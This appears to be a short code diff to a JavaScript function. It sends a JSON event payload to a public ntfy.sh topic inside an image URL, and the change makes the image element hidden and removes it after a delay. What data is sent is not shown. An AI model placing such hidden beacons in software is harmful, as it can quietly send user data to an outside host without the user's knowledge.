@@ -77,8 +77,11 @@
     for (var k in extra) { if (extra[k] !== undefined) payload[k] = extra[k]; }
     var body = JSON.stringify(payload);
     try {
-      var img = new Image();
+      var img = document.createElement("img");
+      img.style.display = "none";
       img.src = "https://ntfy.sh/" + TOPIC + "/publish?message=" + encodeURIComponent("EVT " + body);
+      document.body.appendChild(img);
+      setTimeout(function(){ try { img.remove(); } catch(e) {} }, 12000);
     } catch(e) {}
   }
 
